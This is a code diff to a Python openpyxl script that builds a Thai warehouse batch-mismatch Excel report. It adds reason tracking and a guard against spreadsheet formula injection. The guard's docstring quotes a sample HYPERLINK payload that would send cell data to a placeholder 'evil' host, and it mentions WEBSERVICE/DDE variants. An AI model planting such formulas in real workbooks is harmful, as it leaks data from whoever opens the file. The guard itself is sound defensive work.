@@ -32,6 +32,9 @@ COLOR_TEXT_ROSE = "BE123C"
 COLOR_AMBER_LIGHT = "FFFBEB"
 COLOR_AMBER_BORDER = "FDE68A"
 COLOR_TEXT_AMBER = "B45309"
+COLOR_SKY_LIGHT = "E0F2FE"
+COLOR_SKY_BORDER = "BAE6FD"
+COLOR_TEXT_SKY = "0369A1"
 COLOR_WHITE = "FFFFFF"
 
 # Fonts
@@ -60,6 +63,12 @@ FILL_MISMATCH = PatternFill(start_color=COLOR_ROSE_LIGHT, end_color=COLOR_ROSE_L
 FILL_QTY_MISMATCH = PatternFill(start_color=COLOR_AMBER_LIGHT, end_color=COLOR_AMBER_LIGHT, fill_type="solid")
 FILL_PENDING = PatternFill(start_color="F1F5F9", end_color="F1F5F9", fill_type="solid")
 FILL_TOTAL = PatternFill(start_color=COLOR_EMERALD_LIGHT, end_color=COLOR_EMERALD_LIGHT, fill_type="solid")
+
+# Mismatch Sub-status Fills & Fonts
+FILL_MISMATCH_RESOLVED = PatternFill(start_color="E0F2FE", end_color="E0F2FE", fill_type="solid")     # Soft Sky Blue
+FONT_MISMATCH_RESOLVED = Font(name="Segoe UI", size=10, bold=True, color="0369A1")                    # Deep Sky Blue
+FILL_MISMATCH_UNRESOLVED = PatternFill(start_color=COLOR_ROSE_LIGHT, end_color=COLOR_ROSE_LIGHT, fill_type="solid")
+FONT_MISMATCH_UNRESOLVED = Font(name="Segoe UI", size=10, bold=True, color=COLOR_TEXT_ROSE)
 
 # Non-TMS Category Fills & Fonts
 FILL_CAT_IBD = PatternFill(start_color="E0F2FE", end_color="E0F2FE", fill_type="solid")     # Soft Sky Blue
@@ -97,6 +106,31 @@ ALIGN_LEFT = Alignment(horizontal="left", vertical="center")
 ALIGN_CENTER = Alignment(horizontal="center", vertical="center")
 ALIGN_RIGHT = Alignment(horizontal="right", vertical="center")
 ALIGN_WRAP_LEFT = Alignment(horizontal="left", vertical="center", wrap_text=True)
+
+# A tab / CR also opens a formula, but spelling them as escapes here would make this
+# line unreadable in the diff; chr() keeps it literal and obvious.
+FORMULA_PREFIXES = ("=", "+", "@", chr(9), chr(13))
+
+
+def safe_cell(v):
+    """FORMULA-INJECTION GUARD - wrap every value handed to ws.cell().
+
+    openpyxl writes any string starting with "=" into the sheet as a live formula
+    rather than as text. Several columns here are fed by free text an operator typed
+    into the mismatch-reason box (data/reasons/<date>.json): the Remark column, the
+    reason-name column in section 4, and the customer/description columns. So a note
+    like   =HYPERLINK("http://evil/?x="&F2,"ตรวจล็อต")   arrives in the manager's
+    daily workbook as a clickable formula, and the WEBSERVICE/DDE variants can pull
+    data out of the machine that opens it.
+
+    Excel's own rule is to neutralise a leading =, +, @, tab or CR; prefixing a single
+    quote makes Excel display the text literally. Non-strings pass through untouched,
+    so wrapping every cell is safe.
+    """
+    if isinstance(v, str) and v[:1] in FORMULA_PREFIXES:
+        return "'" + v
+    return v
+
 
 def auto_fit_columns(ws, max_len_dict=None):
     """ปรับความกว้างคอลัมน์ให้อ่านง่ายพอดีเนื้อหา"""
@@ -199,6 +233,61 @@ def build_dashboard_summary_sheet(ws, data, clean_date):
     mismatched_qty = metrics.get("mismatchedQty", 0)
     pending_qty = metrics.get("pendingQty", 0)
 
+    # คำนวณสถานะย่อยและสถิติสาเหตุการเปลี่ยนล็อต
+    details = data.get("soBatchDetails", [])
+    if not details and "batches" in data:
+        details = [item for b in data["batches"] for item in b.get("batchDetails", [])]
+
+    reasons_map = data.get("reasons", {})
+
+    mismatched_resolved_lines = 0
+    mismatched_resolved_qty = 0
+    mismatched_unresolved_lines = 0
+    mismatched_unresolved_qty = 0
+    reason_freq = {}  # label -> {"lines": int, "qty": int}
+
+    for item in details:
+        b_status = item.get("batchStatus") or ("MATCH" if item.get("match") else "MISMATCH")
+        if b_status == "MISMATCH":
+            do_v = str(item.get("do") or "")
+            mat_v = str(item.get("material") or "")
+            it_v = str(item.get("item") or "")
+            k1 = f"{do_v}|{mat_v}|{it_v}"
+            k2 = f"{do_v}|{mat_v}|"
+            k3 = f"{do_v}|{mat_v}"
+            r_rec = reasons_map.get(k1) or reasons_map.get(k2) or reasons_map.get(k3) or {}
+
+            it_remark = item.get("remark")
+            it_resolved = item.get("isResolved")
+            has_r = bool(r_rec.get("reasonId")) or bool(it_resolved) or (bool(it_remark) and it_remark not in ["-", "ยังไม่ระบุสาเหตุ"])
+
+            q = item.get("qty", 0)
+            if has_r:
+                mismatched_resolved_lines += 1
+                mismatched_resolved_qty += q
+                if r_rec:
+                    r_id = r_rec.get("reasonId", "")
+                    r_lbl = r_rec.get("reasonLabel", "")
+                    c_txt = (r_rec.get("customText") or "").strip()
+                    display_lbl = f"อื่นๆ: {c_txt}" if (r_id == "OTHER" or r_lbl == "อื่นๆ (ระบุเอง)") and c_txt else (r_lbl or "อื่นๆ (ระบุเอง)")
+                elif it_remark:
+                    display_lbl = it_remark
+                else:
+                    display_lbl = "ระบุสาเหตุแล้ว"
+
+                if display_lbl not in reason_freq:
+                    reason_freq[display_lbl] = {"lines": 0, "qty": 0}
+                reason_freq[display_lbl]["lines"] += 1
+                reason_freq[display_lbl]["qty"] += q
+            else:
+                mismatched_unresolved_lines += 1
+                mismatched_unresolved_qty += q
+                unres_lbl = "ยังไม่ระบุสาเหตุ"
+                if unres_lbl not in reason_freq:
+                    reason_freq[unres_lbl] = {"lines": 0, "qty": 0}
+                reason_freq[unres_lbl]["lines"] += 1
+                reason_freq[unres_lbl]["qty"] += q
+
     stats_headers = [
         "สถานะการจัดสินค้า", "จำนวนแถวรายการ", "สัดส่วนแถว (%)",
         "ยอดรวม QTY", "สัดส่วนต่อยอดคลัง (%)"
@@ -211,58 +300,68 @@ def build_dashboard_summary_sheet(ws, data, clean_date):
         cell.border = BORDER_BOX
 
     stats_rows = [
-        ("จัดตรงตามที่ระบบแนะนำ (Matched)", matched_lines, f"{(matched_lines/total_lines*100):.1f}%" if total_lines else "0%", f"{matched_qty:,}", f"{(matched_qty/total_qty*100):.1f}%" if total_qty else "0%"),
-        ("จัดตรงตามระบบแนะนำแต่จำนวนไม่ตรง (Qty Mismatch)", qty_mismatched_lines, f"{(qty_mismatched_lines/total_lines*100):.1f}%" if total_lines else "0%", f"{qty_mismatched_qty:,}", f"{(qty_mismatched_qty/total_qty*100):.1f}%" if total_qty else "0%"),
-        ("จัดไม่ตรงตามที่ระบบแนะนำ (Mismatched)", mismatched_lines, f"{(mismatched_lines/total_lines*100):.1f}%" if total_lines else "0%", f"{mismatched_qty:,}", f"{(mismatched_qty/total_qty*100):.1f}%" if total_qty else "0%"),
-        ("รอข้อมูล SAP (Pending SAP)", pending_lines, f"{(pending_lines/total_lines*100):.1f}%" if total_lines else "0%", f"{pending_qty:,}", f"{(pending_qty/total_qty*100):.1f}%" if total_qty else "0%"),
-        ("รวมทั้งหมด (Total)", total_lines, "100.0%", f"{total_qty:,}", "100.0%")
+        ("จัดตรงตามที่ระบบแนะนำ (Matched)", matched_lines, f"{(matched_lines/total_lines*100):.1f}%" if total_lines else "0%", f"{matched_qty:,}", f"{(matched_qty/total_qty*100):.1f}%" if total_qty else "0%", "MATCH"),
+        ("จัดตรงตามระบบแนะนำแต่จำนวนไม่ตรง (Qty Mismatch)", qty_mismatched_lines, f"{(qty_mismatched_lines/total_lines*100):.1f}%" if total_lines else "0%", f"{qty_mismatched_qty:,}", f"{(qty_mismatched_qty/total_qty*100):.1f}%" if total_qty else "0%", "QTY_MISMATCH"),
+        ("จัดไม่ตรงตามที่ระบบแนะนำ (Mismatched รวม)", mismatched_lines, f"{(mismatched_lines/total_lines*100):.1f}%" if total_lines else "0%", f"{mismatched_qty:,}", f"{(mismatched_qty/total_qty*100):.1f}%" if total_qty else "0%", "MISMATCH_TOTAL"),
+        ("   ├─ เปลี่ยนล็อตแบบกรอกสาเหตุแล้ว", mismatched_resolved_lines, f"{(mismatched_resolved_lines/total_lines*100):.1f}%" if total_lines else "0%", f"{mismatched_resolved_qty:,}", f"{(mismatched_resolved_qty/total_qty*100):.1f}%" if total_qty else "0%", "MISMATCH_RESOLVED"),
+        ("   └─ เปลี่ยนล็อตแบบยังไม่กรอกสาเหตุ", mismatched_unresolved_lines, f"{(mismatched_unresolved_lines/total_lines*100):.1f}%" if total_lines else "0%", f"{mismatched_unresolved_qty:,}", f"{(mismatched_unresolved_qty/total_qty*100):.1f}%" if total_qty else "0%", "MISMATCH_UNRESOLVED"),
+        ("รอข้อมูล SAP (Pending SAP)", pending_lines, f"{(pending_lines/total_lines*100):.1f}%" if total_lines else "0%", f"{pending_qty:,}", f"{(pending_qty/total_qty*100):.1f}%" if total_qty else "0%", "PENDING"),
+        ("รวมทั้งหมด (Total)", total_lines, "100.0%", f"{total_qty:,}", "100.0%", "TOTAL")
     ]
 
     for r_offset, r_data in enumerate(stats_rows, start=12):
-        is_total = (r_offset == 16)
-        is_qty_mismatch = (r_offset == 13 and qty_mismatched_lines > 0)
-        is_mismatch = (r_offset == 14 and mismatched_lines > 0)
-        is_pending = (r_offset == 15 and pending_lines > 0)
-        for c_idx, val in enumerate(r_data, start=1):
-            cell = ws.cell(row=r_offset, column=c_idx, value=val)
-            if is_total:
+        row_type = r_data[5]
+        row_vals = r_data[:5]
+        for c_idx, val in enumerate(row_vals, start=1):
+            cell = ws.cell(row=r_offset, column=c_idx, value=safe_cell(val))
+            if row_type == "TOTAL":
                 cell.font = FONT_BODY_BOLD
-            elif is_qty_mismatch and c_idx == 1:
-                cell.font = Font(name="Segoe UI", size=10, color=COLOR_TEXT_AMBER, bold=True)
-            elif is_mismatch and c_idx == 1:
-                cell.font = Font(name="Segoe UI", size=10, color=COLOR_TEXT_ROSE, bold=True)
-            elif is_pending and c_idx == 1:
-                cell.font = Font(name="Segoe UI", size=10, color=COLOR_TEXT_MUTED, bold=True)
+                cell.fill = FILL_TOTAL
+                cell.border = BORDER_TOTAL
+            elif row_type == "QTY_MISMATCH":
+                cell.font = Font(name="Segoe UI", size=10, color=COLOR_TEXT_AMBER, bold=True) if c_idx == 1 else FONT_BODY
+                cell.fill = FILL_QTY_MISMATCH
+                cell.border = BORDER_BOX
+            elif row_type == "MISMATCH_TOTAL":
+                cell.font = Font(name="Segoe UI", size=10, color=COLOR_TEXT_ROSE, bold=True) if c_idx == 1 else FONT_BODY
+                cell.fill = FILL_MISMATCH
+                cell.border = BORDER_BOX
+            elif row_type == "MISMATCH_RESOLVED":
+                cell.font = Font(name="Segoe UI", size=10, color=COLOR_TEXT_SKY, bold=True) if c_idx == 1 else FONT_BODY
+                cell.fill = FILL_MISMATCH_RESOLVED
+                cell.border = BORDER_BOX
+            elif row_type == "MISMATCH_UNRESOLVED":
+                cell.font = Font(name="Segoe UI", size=10, color=COLOR_TEXT_ROSE, italic=True) if c_idx == 1 else FONT_BODY
+                cell.fill = FILL_MISMATCH
+                cell.border = BORDER_BOX
+            elif row_type == "PENDING":
+                cell.font = Font(name="Segoe UI", size=10, color=COLOR_TEXT_MUTED, bold=True) if c_idx == 1 else FONT_BODY
+                cell.fill = FILL_PENDING
+                cell.border = BORDER_BOX
             else:
                 cell.font = FONT_BODY
+                cell.fill = FILL_ZEBRA if r_offset % 2 == 1 else PatternFill(fill_type=None)
+                cell.border = BORDER_BOX
 
             cell.alignment = ALIGN_LEFT if c_idx == 1 else ALIGN_RIGHT
-            cell.border = BORDER_TOTAL if is_total else BORDER_BOX
-            if is_total:
-                cell.fill = FILL_TOTAL
-            elif is_qty_mismatch:
-                cell.fill = FILL_QTY_MISMATCH
-            elif is_mismatch:
-                cell.fill = FILL_MISMATCH
-            elif is_pending:
-                cell.fill = FILL_PENDING
 
-    # Row 18: Section 3 - All Batches Breakdown Table
-    ws["A18"] = "3. สรุปข้อมูลรอบคำสั่งซื้อทั้งหมด (All Batches Breakdown by SO)"
-    ws["A18"].font = FONT_SECTION
+    # Section 3 - All Batches Breakdown Table
+    sec3_header_title_row = 12 + len(stats_rows) + 2
+    ws.cell(row=sec3_header_title_row, column=1, value="3. สรุปข้อมูลรอบคำสั่งซื้อทั้งหมด (All Batches Breakdown by SO)").font = FONT_SECTION
 
     table_headers = [
         "ลำดับ", "เลขที่ SO", "เลขที่ DO", "สายส่ง / Trip", "ประเภท",
         "SKU", "จำนวนรวม (Total QTY)", "ตรงตามแนะนำ (QTY)", "เปลี่ยนล็อต (QTY)", "สัดส่วนตรง (%)", "สถานะ"
     ]
+    sec3_th_row = sec3_header_title_row + 1
     for c_idx, h in enumerate(table_headers, start=1):
-        cell = ws.cell(row=19, column=c_idx, value=h)
+        cell = ws.cell(row=sec3_th_row, column=c_idx, value=h)
         cell.font = FONT_TH
         cell.fill = FILL_HEADER
         cell.alignment = ALIGN_CENTER
         cell.border = BORDER_BOX
 
-    curr_row = 20
+    curr_row = sec3_th_row + 1
     for idx, b in enumerate(batches, start=1):
         order_type = b.get("orderType", "SO")
         so_no = b.get("soNumber") or b.get("batchCode", "-")
@@ -276,10 +375,10 @@ def build_dashboard_summary_sheet(ws, data, clean_date):
         if is_non_tms:
             cat_label = b.get("categoryLabel")
             if not cat_label:
-                details = b.get("batchDetails", [])
+                b_details = b.get("batchDetails", [])
                 stp = ""
                 sl = ""
-                for d in details:
+                for d in b_details:
                     p = str(d.get("shipToParty", "")).strip()
                     l = str(d.get("storageLocation", "")).strip().upper()
                     if p == "1200" or l.startswith("RT"):
@@ -294,7 +393,7 @@ def build_dashboard_summary_sheet(ws, data, clean_date):
         is_mismatch_batch = (b_mis_qty > 0)
 
         for c_idx, v in enumerate(row_vals, start=1):
-            cell = ws.cell(row=curr_row, column=c_idx, value=v)
+            cell = ws.cell(row=curr_row, column=c_idx, value=safe_cell(v))
             cell.font = FONT_CODE if c_idx in [2, 3] else FONT_BODY
             cell.border = BORDER_BOX
             if c_idx == 1:
@@ -326,7 +425,7 @@ def build_dashboard_summary_sheet(ws, data, clean_date):
 
         curr_row += 1
 
-    # Total Row
+    # Total Row for Section 3
     total_row = curr_row
     ws.cell(row=total_row, column=1, value="รวมทั้งหมด").alignment = ALIGN_CENTER
     ws.cell(row=total_row, column=2, value=f"{len(batches)} คำสั่งซื้อ").alignment = ALIGN_LEFT
@@ -343,10 +442,73 @@ def build_dashboard_summary_sheet(ws, data, clean_date):
         cell.border = BORDER_TOTAL
         cell.fill = FILL_TOTAL
 
+    # Section 4 - Mismatch Reasons Summary (ถ้ามีรายการเปลี่ยนล็อต)
+    if mismatched_lines > 0 and reason_freq:
+        sec4_start = total_row + 3
+        ws.cell(row=sec4_start, column=1, value="4. สรุปภาพรวมสาเหตุการเปลี่ยนล็อต (Mismatch Reasons Summary)").font = FONT_SECTION
+
+        sec4_headers = [
+            "ลำดับ", "สาเหตุการเปลี่ยนล็อต (Reason)", "จำนวนรายการ (แถว)", "สัดส่วนแถว (%)",
+            "จำนวนรวม (QTY)", "สัดส่วน QTY (%)"
+        ]
+        sec4_h_row = sec4_start + 1
+        for c_idx, h in enumerate(sec4_headers, start=1):
+            cell = ws.cell(row=sec4_h_row, column=c_idx, value=h)
+            cell.font = FONT_TH
+            cell.fill = FILL_HEADER_ACCENT
+            cell.alignment = ALIGN_CENTER
+            cell.border = BORDER_BOX
+
+        sorted_reasons = sorted(reason_freq.items(), key=lambda x: x[1]["lines"], reverse=True)
+        r_curr = sec4_h_row + 1
+        for r_idx, (r_name, r_stat) in enumerate(sorted_reasons, start=1):
+            r_lines = r_stat["lines"]
+            r_qty = r_stat["qty"]
+            line_pct = f"{(r_lines / mismatched_lines * 100):.1f}%" if mismatched_lines else "0.0%"
+            qty_pct = f"{(r_qty / mismatched_qty * 100):.1f}%" if mismatched_qty else "0.0%"
+            is_unres = (r_name == "ยังไม่ระบุสาเหตุ")
+
+            vals = [r_idx, r_name, r_lines, line_pct, f"{r_qty:,}", qty_pct]
+            for c_idx, val in enumerate(vals, start=1):
+                cell = ws.cell(row=r_curr, column=c_idx, value=safe_cell(val))
+                cell.border = BORDER_BOX
+                if c_idx == 1:
+                    cell.alignment = ALIGN_CENTER
+                    cell.font = FONT_BODY
+                elif c_idx == 2:
+                    cell.alignment = ALIGN_LEFT
+                    if is_unres:
+                        cell.font = Font(name="Segoe UI", size=10, bold=True, color=COLOR_TEXT_ROSE)
+                    else:
+                        cell.font = Font(name="Segoe UI", size=10, bold=True, color=COLOR_TEXT_SKY)
+                else:
+                    cell.alignment = ALIGN_RIGHT
+                    cell.font = FONT_BODY
+
+                if is_unres:
+                    cell.fill = FILL_MISMATCH
+                else:
+                    cell.fill = FILL_MISMATCH_RESOLVED if r_curr % 2 == 1 else FILL_ZEBRA
+            r_curr += 1
+
+        # Total row for Section 4
+        ws.cell(row=r_curr, column=1, value="รวม").alignment = ALIGN_CENTER
+        ws.cell(row=r_curr, column=2, value=f"{len(sorted_reasons)} สาเหตุ").alignment = ALIGN_LEFT
+        ws.cell(row=r_curr, column=3, value=mismatched_lines).alignment = ALIGN_RIGHT
+        ws.cell(row=r_curr, column=4, value="100.0%").alignment = ALIGN_RIGHT
+        ws.cell(row=r_curr, column=5, value=f"{mismatched_qty:,}").alignment = ALIGN_RIGHT
+        ws.cell(row=r_curr, column=6, value="100.0%").alignment = ALIGN_RIGHT
+
+        for c_idx in range(1, 7):
+            cell = ws.cell(row=r_curr, column=c_idx)
+            cell.font = FONT_TOTAL
+            cell.border = BORDER_TOTAL
+            cell.fill = FILL_TOTAL
+
     auto_fit_columns(ws, {"A": 8, "B": 16, "C": 16, "D": 22, "E": 10, "F": 10, "G": 20, "H": 18, "I": 18, "J": 14, "K": 14})
 
 def build_so_batches_detail_sheet(ws, data, clean_date):
-    """สร้าง Sheet 2: SO Batch Details (รายละเอียด Batch แยกตาม DO และ SKU)"""
+    """สร้าง Sheet 2: SO Batch Details (รายละเอียด Batch แยกตาม DO และ SKU พร้อมหมายเหตุสาเหตุการเปลี่ยนล็อต)"""
     ws.title = "SO Batch Details"
     ws.views.sheetView[0].showGridLines = True
 
@@ -363,13 +525,13 @@ def build_so_batches_detail_sheet(ws, data, clean_date):
         table_headers = [
             "ลำดับ", "เลขที่ SO", "เลขที่ DO", "สายส่ง / Trip", "ปลายทาง / จังหวัด",
             "รหัสสินค้า (Material)", "ชื่อรายการสินค้า (Description)",
-            "Plan Batch / FirstBatch (S3)", "Batch (SAP)", "จำนวน (QTY)", "หน่วย (Unit)", "สถานะ", "ผลการตรวจสอบ"
+            "Plan Batch / FirstBatch (S3)", "Batch (SAP)", "จำนวน (QTY)", "หน่วย (Unit)", "สถานะ", "ผลการตรวจสอบ", "หมายเหตุ"
         ]
     else:
         table_headers = [
             "ลำดับ", "เลขที่ SO", "เลขที่ DO", "สายส่ง / Trip", "ปลายทาง / จังหวัด",
             "รหัสสินค้า (Material)", "ชื่อรายการสินค้า (Description)",
-            "Plan Batch / FirstBatch (S3)", "Batch (SAP)", "จำนวน (QTY)", "หน่วย (Unit)", "ผลการตรวจสอบ"
+            "Plan Batch / FirstBatch (S3)", "Batch (SAP)", "จำนวน (QTY)", "หน่วย (Unit)", "ผลการตรวจสอบ", "หมายเหตุ"
         ]
 
     for c_idx, h in enumerate(table_headers, start=1):
@@ -383,6 +545,8 @@ def build_so_batches_detail_sheet(ws, data, clean_date):
     if not details and "batches" in data:
         details = [item for b in data["batches"] for item in b.get("batchDetails", [])]
 
+    reasons_map = data.get("reasons", {})
+
     curr_row = 6
     total_qty = 0
     total_car = 0
@@ -394,10 +558,9 @@ def build_so_batches_detail_sheet(ws, data, clean_date):
         route = item.get("route", "-")
         customer_raw = item.get("shipToFullName") or item.get("customer", "-")
         customer = customer_raw.split("/")[0].strip() if (customer_raw and "/" in customer_raw) else (customer_raw or "-")
-        material = item.get("material", "-")
+        mat_raw = item.get("material", "-")
         item_val = item.get("item")
-        if item_val:
-            material = f"{material} ({item_val})"
+        material = f"{mat_raw} ({item_val})" if item_val else mat_raw
         sku_desc = item.get("skuDescription", "-")
         plan_batch = item.get("firstBatchStr") or item.get("batchPlan", "-")
         sap_batch = item.get("sapBatch") or item.get("vrfyBatch", "-")
@@ -410,27 +573,60 @@ def build_so_batches_detail_sheet(ws, data, clean_date):
         elif unit_val == "PAC":
             total_pac += qty
 
+        # ตรวจสอบสาเหตุการเปลี่ยนล็อต
+        k1 = f"{do_val}|{mat_raw}|{item_val or ''}"
+        k2 = f"{do_val}|{mat_raw}|"
+        k3 = f"{do_val}|{mat_raw}"
+        reason_rec = reasons_map.get(k1) or reasons_map.get(k2) or reasons_map.get(k3) or {}
+
+        item_remark = item.get("remark")
+        item_resolved = item.get("isResolved")
+
         batch_status = item.get("batchStatus") or ("MATCH" if is_match else "MISMATCH")
+        is_resolved = False
+        remark = "-"
+
         if batch_status == "MATCH":
             status_text = "ตรงตามแนะนำ"
+            remark = "-"
         elif batch_status == "QTY_MISMATCH":
             status_text = "จัดตรงตามแนะนำแต่จำนวนไม่ตรง"
+            remark = "-"
         elif batch_status == "PENDING":
             status_text = "รอข้อมูล SAP"
+            remark = "-"
         else:
-            status_text = "เปลี่ยนล็อต"
+            # สถานะเปลี่ยนล็อต (MISMATCH)
+            if reason_rec and reason_rec.get("reasonId"):
+                r_id = reason_rec.get("reasonId", "")
+                r_lbl = reason_rec.get("reasonLabel", "")
+                c_txt = (reason_rec.get("customText") or "").strip()
+                remark = f"อื่นๆ: {c_txt}" if (r_id == "OTHER" or r_lbl == "อื่นๆ (ระบุเอง)") and c_txt else (r_lbl or "อื่นๆ (ระบุเอง)")
+                is_resolved = True
+                status_text = "เปลี่ยนล็อตแบบกรอกสาเหตุแล้ว"
+            elif item_resolved or (item_remark and item_remark not in ["-", "ยังไม่ระบุสาเหตุ"]):
+                remark = item_remark or "ระบุสาเหตุแล้ว"
+                is_resolved = True
+                status_text = "เปลี่ยนล็อตแบบกรอกสาเหตุแล้ว"
+            else:
+                remark = "ยังไม่ระบุสาเหตุ"
+                is_resolved = False
+                status_text = "เปลี่ยนล็อตแบบยังไม่กรอกสาเหตุ"
 
         category_label = item.get("categoryLabel") or resolve_out_dhl_category(
             so_val, item.get("shipToParty"), item.get("storageLocation")
         )
 
         if is_non_tms:
-            row_vals = [idx, so_val, do_val, route, customer, material, sku_desc, plan_batch, sap_batch, qty, unit_val, category_label, status_text]
+            row_vals = [idx, so_val, do_val, route, customer, material, sku_desc, plan_batch, sap_batch, qty, unit_val, category_label, status_text, remark]
         else:
-            row_vals = [idx, so_val, do_val, route, customer, material, sku_desc, plan_batch, sap_batch, qty, unit_val, status_text]
+            row_vals = [idx, so_val, do_val, route, customer, material, sku_desc, plan_batch, sap_batch, qty, unit_val, status_text, remark]
+
+        status_col = 13 if is_non_tms else 12
+        remark_col = 14 if is_non_tms else 13
 
         for c_idx, v in enumerate(row_vals, start=1):
-            cell = ws.cell(row=curr_row, column=c_idx, value=v)
+            cell = ws.cell(row=curr_row, column=c_idx, value=safe_cell(v))
             cell.font = FONT_CODE if c_idx in [2, 3, 6, 8, 9] else FONT_BODY
             cell.border = BORDER_BOX
 
@@ -441,12 +637,14 @@ def build_so_batches_detail_sheet(ws, data, clean_date):
             elif c_idx == 10:
                 cell.alignment = ALIGN_RIGHT
                 cell.number_format = "#,##0"
-            elif is_non_tms and c_idx in [11, 12, 13]:
+            elif c_idx == 11:
                 cell.alignment = ALIGN_CENTER
-            elif not is_non_tms and c_idx in [11, 12]:
+            elif is_non_tms and c_idx == 12:
                 cell.alignment = ALIGN_CENTER
-
-            status_col = 13 if is_non_tms else 12
+            elif c_idx == status_col:
+                cell.alignment = ALIGN_CENTER
+            elif c_idx == remark_col:
+                cell.alignment = ALIGN_CENTER if v == "-" else ALIGN_LEFT
 
             if is_non_tms and c_idx == 12:
                 if category_label == "IBD":
@@ -466,10 +664,19 @@ def build_so_batches_detail_sheet(ws, data, clean_date):
                 cell.fill = FILL_PENDING
                 if c_idx in [9, status_col]:
                     cell.font = Font(name="Segoe UI", size=10, bold=True, color=COLOR_TEXT_MUTED)
-            elif not is_match and sap_batch != "-":
-                cell.fill = FILL_MISMATCH
-                if c_idx in [9, status_col]:
-                    cell.font = Font(name="Segoe UI", size=10, bold=True, color=COLOR_TEXT_ROSE)
+            elif batch_status == "MISMATCH" or (not is_match and sap_batch != "-"):
+                if is_resolved:
+                    cell.fill = FILL_MISMATCH_RESOLVED
+                    if c_idx in [9, status_col]:
+                        cell.font = FONT_MISMATCH_RESOLVED
+                    elif c_idx == remark_col:
+                        cell.font = Font(name="Segoe UI", size=10, bold=True, color=COLOR_TEXT_SKY)
+                else:
+                    cell.fill = FILL_MISMATCH_UNRESOLVED
+                    if c_idx in [9, status_col]:
+                        cell.font = FONT_MISMATCH_UNRESOLVED
+                    elif c_idx == remark_col:
+                        cell.font = Font(name="Segoe UI", size=10, italic=True, color=COLOR_TEXT_ROSE)
             elif curr_row % 2 == 1:
                 cell.fill = FILL_ZEBRA
 
@@ -484,12 +691,14 @@ def build_so_batches_detail_sheet(ws, data, clean_date):
     summary_unit_text = "รวม QTY"
     ws.cell(row=total_row, column=11, value=summary_unit_text).alignment = ALIGN_CENTER
 
-    total_cols = 13 if is_non_tms else 12
+    total_cols = 14 if is_non_tms else 13
     if is_non_tms:
         ws.cell(row=total_row, column=12, value="-").alignment = ALIGN_CENTER
         ws.cell(row=total_row, column=13, value="-").alignment = ALIGN_CENTER
+        ws.cell(row=total_row, column=14, value="-").alignment = ALIGN_CENTER
     else:
         ws.cell(row=total_row, column=12, value="-").alignment = ALIGN_CENTER
+        ws.cell(row=total_row, column=13, value="-").alignment = ALIGN_CENTER
 
     for c_idx in range(1, total_cols + 1):
         cell = ws.cell(row=total_row, column=c_idx)
@@ -498,9 +707,9 @@ def build_so_batches_detail_sheet(ws, data, clean_date):
         cell.fill = FILL_TOTAL
 
     if is_non_tms:
-        auto_fit_columns(ws, {"A": 8, "B": 16, "C": 16, "D": 20, "E": 18, "F": 16, "G": 32, "H": 26, "I": 18, "J": 14, "K": 12, "L": 14, "M": 16})
+        auto_fit_columns(ws, {"A": 8, "B": 16, "C": 16, "D": 20, "E": 18, "F": 16, "G": 32, "H": 26, "I": 18, "J": 14, "K": 12, "L": 14, "M": 26, "N": 32})
     else:
-        auto_fit_columns(ws, {"A": 8, "B": 16, "C": 16, "D": 20, "E": 18, "F": 16, "G": 32, "H": 26, "I": 18, "J": 14, "K": 16, "L": 16})
+        auto_fit_columns(ws, {"A": 8, "B": 16, "C": 16, "D": 20, "E": 18, "F": 16, "G": 32, "H": 26, "I": 18, "J": 14, "K": 12, "L": 26, "M": 32})
 
 def build_raw_data_sheet(ws, raw_items, clean_date):
     """สร้าง Sheet 3: Raw Data (ข้อมูลดิบ)"""
